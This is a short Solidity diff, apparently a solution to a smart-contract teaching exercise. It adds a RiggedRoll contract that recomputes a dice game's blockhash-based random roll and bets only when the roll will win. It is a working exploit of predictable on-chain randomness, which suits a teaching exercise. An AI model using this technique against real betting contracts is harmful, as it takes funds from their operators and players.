@@ -9,7 +9,8 @@ contract RiggedRoll is Ownable {
     /// Errors //////
     /////////////////
 
-    // Errors go here...
+    error NotEnoughETH(uint256 required, uint256 available);
+    error NotWinningRoll(uint256 roll);
 
     //////////////////////
     /// State Variables //
@@ -29,5 +30,20 @@ contract RiggedRoll is Ownable {
     /// Functions /////
     ///////////////////
 
-    // Functions go here...
+    receive() external payable { }
+
+    function riggedRoll() external {
+        uint256 required = 0.002 ether;
+        uint256 available = address(this).balance;
+        if (available < required) revert NotEnoughETH(required, available);
+
+        bytes32 prevHash = blockhash(block.number - 1);
+        uint256 nonce = diceGame.nonce();
+        bytes32 hash = keccak256(abi.encodePacked(prevHash, address(diceGame), nonce));
+        uint256 roll = uint256(hash) % 16;
+
+        if (roll > 5) revert NotWinningRoll(roll);
+
+        diceGame.rollTheDice{ value: required }();
+    }
 }
